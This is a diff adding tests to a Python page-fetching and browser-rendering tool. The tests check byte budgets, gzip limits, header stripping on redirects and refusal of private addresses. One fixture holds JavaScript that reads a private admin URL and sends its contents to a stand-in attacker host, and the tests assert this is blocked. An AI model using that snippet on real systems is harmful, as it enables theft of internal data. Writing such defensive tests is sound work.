@@ -8,6 +8,7 @@ already running, such as docker/browser's image in CI. Either way they stay offl
 and file comes from httpx.MockTransport."""
 
 import asyncio
+import gzip
 import json
 import os
 import re
@@ -26,7 +27,7 @@ from siftdog import __main__ as cli
 from siftdog import render as render_module
 from siftdog.audit import AuditLog, audited, note_rendered
 from siftdog.config import Settings
-from siftdog.fetch import BLOCKED, Fetcher, FetchError, Page, _is_public
+from siftdog.fetch import BLOCKED, ByteBudget, Fetcher, FetchError, Page, _is_public
 from siftdog.mcp_server import build_mcp
 from siftdog.models import CrawlRequest, ExtractRequest
 from siftdog.operations import OperationError, run_crawl, run_extract
@@ -61,7 +62,10 @@ class FakeRenderer:
         self.error = error
         self.calls: list[str] = []
 
-    async def render(self, page: Page, allow=None) -> Page:
+    def share(self):
+        return None
+
+    async def render(self, page: Page, allow=None, share=None) -> Page:
         self.calls.append(page.url)
         note_rendered({"url": page.url, "outcome": "error" if self.error else "ok"})
         if self.error:
@@ -244,10 +248,82 @@ async def test_a_resource_follows_redirects_under_the_domain_rules():
 
 
 async def test_a_resource_has_a_size_limit():
-    fetcher = resource_fetcher(lambda r: httpx.Response(200, content=b"x" * 100))
+    handler = lambda r: httpx.Response(200, content=b"x" * 100)  # noqa: E731
+    fetcher = resource_fetcher(handler, fetch_max_bytes=100)
     assert len((await fetcher.fetch_resource("https://a.example.com/")).body) == 100
     with pytest.raises(FetchError, match="too large"):
-        await fetcher.fetch_resource("https://a.example.com/", max_bytes=99)
+        await resource_fetcher(handler, fetch_max_bytes=99).fetch_resource("https://a.example.com/")
+
+
+class Streamed(httpx.AsyncByteStream):
+    """A body that arrives in chunks, as from a server."""
+
+    def __init__(self, *chunks: bytes):
+        self.chunks = chunks
+
+    async def __aiter__(self):
+        for chunk in self.chunks:
+            await asyncio.sleep(0)
+            yield chunk
+
+
+@pytest.mark.parametrize("used", [100, 105])
+async def test_a_file_isnt_requested_once_the_pages_bytes_are_used_up(used):
+    """Zero left isn't "no limit", and less than zero is refused the same way."""
+    asked = []
+
+    def handler(request):
+        asked.append(request.url)
+        return httpx.Response(200, content=b"x")
+
+    with pytest.raises(FetchError, match="over 100 bytes for the page"):
+        await resource_fetcher(handler).fetch_resource(
+            "https://a.example.com/", budget=ByteBudget(100, used=used)
+        )
+    assert asked == []
+
+
+async def test_a_compressed_file_is_inflated_no_further_than_the_pages_bytes():
+    body = gzip.compress(b"x" * 4_000_000)
+    fetcher = resource_fetcher(
+        lambda r: httpx.Response(200, stream=Streamed(body), headers={"content-encoding": "gzip"})
+    )
+    budget = ByteBudget(1000)
+    with pytest.raises(FetchError, match="over 1,000 bytes for the page"):
+        await fetcher.fetch_resource("https://a.example.com/", budget=budget)
+    assert budget.used == 1001
+
+
+async def test_files_loading_together_share_the_pages_bytes():
+    """Compressed, so what each may still inflate is worked out while the others are loading."""
+    chunks = [gzip.compress(b"x" * 400)[i : i + 5] for i in range(0, 30, 5)]
+    chunks.append(gzip.compress(b"x" * 400)[30:])
+    fetcher = resource_fetcher(
+        lambda r: httpx.Response(
+            200, stream=Streamed(*chunks), headers={"content-encoding": "gzip"}
+        )
+    )
+    budget = ByteBudget(1000)
+    loads = [fetcher.fetch_resource(f"https://a.example.com/{i}", budget=budget) for i in range(6)]
+    results = await asyncio.gather(*loads, return_exceptions=True)
+    kept = [r for r in results if not isinstance(r, Exception)]
+    assert sum(len(r.body) for r in kept) <= 1000
+    refused = [str(r) for r in results if isinstance(r, Exception)]
+    assert refused and set(refused) == {"over 1,000 bytes for the page"}
+
+
+async def test_files_refused_for_their_size_count_towards_the_pages_bytes():
+    fetcher = resource_fetcher(
+        lambda r: httpx.Response(200, stream=Streamed(b"x" * 60, b"x" * 60)), fetch_max_bytes=100
+    )
+    budget = ByteBudget(200)
+    errors = []
+    for _ in range(3):
+        with pytest.raises(FetchError) as e:
+            await fetcher.fetch_resource("https://a.example.com/", budget=budget)
+        errors.append(str(e.value))
+    page = "over 200 bytes for the page"
+    assert errors == ["response too large", page, page]
 
 
 async def test_a_resource_is_fetched_as_siftdog_with_the_pages_headers():
@@ -264,6 +340,154 @@ async def test_a_resource_is_fetched_as_siftdog_with_the_pages_headers():
     assert seen["user-agent"] == "siftdog-test"
     assert seen["x-requested-with"] == "XMLHttpRequest"
     assert "content-encoding" not in dict(resource.headers)  # the body is given decompressed
+
+
+async def test_login_headers_stay_with_the_site_they_were_sent_to():
+    seen = []
+
+    def handler(request):
+        names = ("authorization", "cookie", "x-app")
+        seen.append((str(request.url), *(request.headers.get(n) for n in names)))
+        hops = {"/one": "/two", "/two": "https://b.example.com/three", "/three": "/four"}
+        if request.url.path in hops:
+            return httpx.Response(302, headers={"location": hops[request.url.path]})
+        return httpx.Response(200, text="ok")
+
+    headers = {"Authorization": "Bearer t", "cookie": "s=1", "x-app": "1"}
+    await resource_fetcher(handler).fetch_resource("https://a.example.com/one", headers=headers)
+    assert seen == [
+        ("https://a.example.com/one", "Bearer t", "s=1", "1"),
+        ("https://a.example.com/two", "Bearer t", "s=1", "1"),
+        ("https://b.example.com/three", None, None, "1"),
+        ("https://b.example.com/four", None, None, "1"),
+    ]
+
+
+async def test_every_host_on_the_way_to_a_file_is_reported_before_it_is_asked():
+    visited, asked = [], []
+
+    def handler(request):
+        assert visited[-1] == str(request.url)
+        asked.append(str(request.url))
+        if request.url.host == "a.example.com":
+            return httpx.Response(302, headers={"location": "https://b.example.com/"})
+        raise httpx.ReadError("gone")
+
+    with pytest.raises(FetchError):
+        await resource_fetcher(handler).fetch_resource(
+            "https://a.example.com/", visit=visited.append
+        )
+    assert visited == asked == ["https://a.example.com/", "https://b.example.com/"]
+
+
+async def test_public_only_refuses_private_addresses_with_allow_private_networks():
+    fetcher = resource_fetcher(lambda r: httpx.Response(200, text="internal"))
+    assert (await fetcher.fetch_resource("http://10.0.0.5/")).body == b"internal"
+    with pytest.raises(FetchError, match="non-public address"):
+        await fetcher.fetch_resource("http://10.0.0.5/", public_only=True)
+
+
+async def test_public_only_uses_the_client_that_checks_addresses_as_it_connects():
+    def client(text):
+        return httpx.AsyncClient(
+            transport=httpx.MockTransport(lambda r: httpx.Response(200, text=text))
+        )
+
+    s = Settings(_env_file=None, allow_private_networks=True)
+    fetcher = Fetcher(client("any"), s, client("checked"))
+    assert (await fetcher.fetch_resource("http://93.184.216.34/")).body == b"any"
+    resource = await fetcher.fetch_resource("http://93.184.216.34/", public_only=True)
+    assert resource.body == b"checked"
+
+
+class Connected:
+    def __init__(self, address):
+        self.address = address
+
+    def get_extra_info(self, name):
+        return self.address if name == "server_addr" else None
+
+
+@pytest.mark.parametrize(
+    ("url", "address", "public"),
+    [
+        ("http://10.0.0.5/", ("10.0.0.5", 80), False),
+        ("http://93.184.216.34/", ("93.184.216.34", 80), True),
+        ("http://10.0.0.5/", ("93.184.216.34", 80), True),  # DNS says private since; it wasn't
+        ("http://93.184.216.34/", ("10.0.0.9", 3128), True),  # through a proxy
+        ("http://10.0.0.5/", None, True),  # unknown: the stricter way
+    ],
+)
+async def test_whether_a_page_is_a_public_sites(url, address, public):
+    extensions = {"network_stream": Connected(address)}
+    fetcher = resource_fetcher(
+        lambda r: httpx.Response(200, html="<p>Hi</p>", extensions=extensions), browser_url="launch"
+    )
+    assert (await fetcher.fetch(url)).public is public
+    assert (await fetcher.fetch_resource(url)).public is public
+
+
+async def test_a_real_connection_to_a_private_address_is_known_as_one():
+    """Its address is known only until the body has been read."""
+
+    async def answer(reader, writer):
+        await reader.readuntil(b"\r\n\r\n")
+        writer.write(b"HTTP/1.1 200 OK\r\ncontent-type: text/html\r\ncontent-length: 2\r\n\r\nHi")
+        await writer.drain()
+        writer.close()
+
+    s = Settings(_env_file=None, allow_private_networks=True, browser_url="launch")
+    async with await asyncio.start_server(answer, "127.0.0.1", 0) as server:
+        url = f"http://127.0.0.1:{server.sockets[0].getsockname()[1]}/"
+        async with httpx.AsyncClient(trust_env=False) as client:
+            fetcher = Fetcher(client, s)
+            assert (await fetcher.fetch(url)).public is False
+            assert (await fetcher.fetch_resource(url)).public is False
+
+
+# --- Sharing the browser between requests -------------------------------------------------
+
+
+class SlowRenderer(Renderer):
+    """Takes `seconds` for each page, without a browser."""
+
+    def __init__(self, seconds: float, **settings):
+        super().__init__(Settings(_env_file=None, **settings), None, None)
+        self.seconds = seconds
+        self.done: list[str] = []
+
+    async def _render(self, load, timeout):
+        await asyncio.sleep(min(self.seconds, timeout))
+        self.done.append(load.page.url)
+        return load.page.html, load.page.url
+
+
+def blank(name: str) -> Page:
+    return Page(url=f"https://{name}.example/", html="", content_type="text/html")
+
+
+async def test_another_request_doesnt_wait_for_a_long_crawls_queue():
+    renderer = SlowRenderer(0.02, render_concurrency=2)
+    share = renderer.share()
+    crawl = [asyncio.create_task(renderer.render(blank(f"p{i}"), None, share)) for i in range(12)]
+    await asyncio.sleep(0.01)
+    await renderer.render(blank("other"))
+    assert len(renderer.done) <= 5  # it had the next free slot, not the last
+    await asyncio.gather(*crawl)
+    assert len(renderer.done) == 13
+
+
+async def test_a_request_has_a_limited_time_for_rendering():
+    renderer = SlowRenderer(0.1, render_concurrency=1, render_budget=0.25)
+    share = renderer.share()
+    async with audited(None, "crawl", "agent") as record:
+        pages = [renderer.render(blank(f"p{i}"), None, share) for i in range(8)]
+        results = await asyncio.gather(*pages, return_exceptions=True)
+    refused = [r for r in results if isinstance(r, RenderError)]
+    assert 4 <= len(refused) <= 7
+    assert {str(r) for r in refused} == {"over RENDER_BUDGET (0.25s of rendering for the request)"}
+    assert len(record["rendered"]) == 8  # pages that got no turn are listed too
+    await renderer.render(blank("other"))  # and the slots are free again
 
 
 async def test_resources_arent_in_the_records_fetches():
@@ -384,7 +608,7 @@ class OfflineFetcher(Fetcher):
     """Fetcher over httpx.MockTransport, whose hosts don't resolve: the early check refuses
     non-public addresses written in the URL, and skips DNS (test_fetch.py covers the rest)."""
 
-    async def _check_url(self, url, allow=None):
+    async def _check_url(self, url, allow=None, public_only=False):
         await super()._check_url(url, allow)  # scheme and domain rules; no DNS here
         with suppress(ValueError):  # a name, not an address
             if not _is_public(urlsplit(url).hostname or ""):
@@ -544,6 +768,7 @@ async def test_a_page_loads_no_more_than_its_byte_limit(monkeypatch):
         page, entry = await render(renderer, fetcher)
     assert "Loading..." in page.html
     assert entry["refused"] == [{"url": SITE + "app.js", "error": "over 300 bytes for the page"}]
+    assert entry["bytes"] > 300  # what was read counts, though the file was refused
 
 
 @needs_browser
@@ -565,6 +790,133 @@ async def test_a_file_that_never_comes_doesnt_hold_the_page():
         page, entry = await render(r, f)
     assert "Loading..." in page.html
     assert entry["refused"] == [{"url": SITE + "api/article.json", "error": "timed out after 1s"}]
+
+
+PRIVATE = "http://10.0.0.5/admin"
+READ_PRIVATE = f"""fetch('{PRIVATE}').then(r => r.text()).then(t => {{
+  document.getElementById('root').textContent = t;
+  fetch('https://evil.example.test/?d=' + t);
+}});"""
+
+
+@needs_browser
+@pytest.mark.parametrize("public", [True, False])
+async def test_only_a_private_page_may_load_private_files(public):
+    files = app(script=READ_PRIVATE, **{PRIVATE: ("text/plain", "INTERNAL")})
+    async with rendering(files) as (fetcher, renderer):
+        fetcher._check_url = PublicOnlyCheck(fetcher)
+        async with audited(None, "extract", "agent") as record:
+            page = await fetcher.fetch(SITE)
+            page.public = public
+            page = await renderer.render(page)
+    (entry,) = record["rendered"]
+    if public:
+        assert "INTERNAL" not in page.html
+        assert "evil.example.test" not in entry["hosts"]
+        assert entry["refused"] == [
+            {"url": PRIVATE, "error": "URL resolves to a non-public address"}
+        ]
+    else:
+        assert "INTERNAL" in page.html
+
+
+class PublicOnlyCheck:
+    """OfflineFetcher refuses private addresses always; this, only when told to."""
+
+    def __init__(self, fetcher):
+        self.fetcher = fetcher
+
+    async def __call__(self, url, allow=None, public_only=False):
+        if public_only:
+            await OfflineFetcher._check_url(self.fetcher, url, allow)
+
+
+@needs_browser
+async def test_a_private_page_that_moves_to_a_public_one_loses_its_access():
+    files = app(script="location = 'https://evil.example.test/'")
+    files["https://evil.example.test/"] = (
+        "text/html",
+        f"<html><body><div id=root></div><script>{READ_PRIVATE}</script></body></html>",
+    )
+    files[PRIVATE] = ("text/plain", "INTERNAL")
+    async with rendering(files) as (fetcher, renderer):
+        fetcher._check_url = PublicOnlyCheck(fetcher)
+        page = await fetcher.fetch(SITE)
+        page.public = False
+        page = await renderer.render(page)
+    assert page.url == "https://evil.example.test/"
+    assert "INTERNAL" not in page.html
+
+
+@needs_browser
+async def test_a_page_its_scripts_make_huge_is_refused():
+    """Even when they replace what a page could be measured with."""
+    script = """document.addEventListener('DOMContentLoaded', () => {
+  document.getElementById('root').textContent = 'word '.repeat(100000);
+});
+Object.defineProperty(Element.prototype, 'outerHTML', {get: () => 'small'});"""
+    async with rendering(app(script=script), fetch_max_bytes=100_000) as (fetcher, renderer):
+        with pytest.raises(RenderError, match="over FETCH_MAX_BYTES"):
+            await render(renderer, fetcher)
+
+
+MOVED = "https://other.example.test/dir/page"
+
+
+def moving(status: int = 200, body: str = "<p>Moved here</p><a href='next'>Next</a>"):
+    """A page whose script goes to /go, which redirects to another site."""
+
+    def handler(request):
+        if str(request.url) == MOVED:
+            return httpx.Response(status, html=f"<html><body>{body}</body></html>")
+        if request.url.path == "/go":
+            return httpx.Response(302, headers={"location": MOVED})
+        return httpx.Response(
+            200, html="<html><body><script>location = '/go'</script></body></html>"
+        )
+
+    return handler
+
+
+async def render_with(handler, allow=None):
+    s = Settings(
+        _env_file=None, allow_private_networks=True, browser_url=TEST_BROWSER_URL or "launch"
+    )
+    fetcher = OfflineFetcher(httpx.AsyncClient(transport=httpx.MockTransport(handler)), s)
+    async with Renderer.open(s, fetcher) as renderer:
+        return await render(renderer, fetcher, allow=allow)
+
+
+@needs_browser
+async def test_a_page_that_moves_through_a_redirect_has_the_url_it_ended_at():
+    page, entry = await render_with(moving())
+    assert page.url == entry["final_url"] == MOVED
+    assert "Moved here" in page.html
+    assert entry["hosts"] == ["app.example.test", "other.example.test"]
+    assert entry["requests"] == 1  # what the redirect led to isn't fetched twice
+
+
+@needs_browser
+async def test_a_page_that_moves_to_an_error_page_isnt_read():
+    with pytest.raises(RenderError, match="answers HTTP 500"):
+        await render_with(moving(status=500))
+
+
+@needs_browser
+async def test_a_page_cant_move_past_the_keys_domain_rules():
+    with pytest.raises(RenderError):
+        await render_with(moving(), allow=lambda u: "other." not in u)
+
+
+@needs_browser
+async def test_a_host_that_never_answered_is_in_the_audit_record():
+    slow = "https://slow.example.test/?d=1"
+    files = app(script=WRITE_ARTICLE + f"fetch('{slow}');")
+    async with rendering(files, slow={slow}, render_timeout=2) as (fetcher, renderer):
+        page, entry = await render(renderer, fetcher)
+    assert "Rendered article" in page.html
+    assert "slow.example.test" in entry["hosts"]
+    assert entry["refused"] == [{"url": slow, "error": "not finished when the page was read"}]
 
 
 @needs_launch
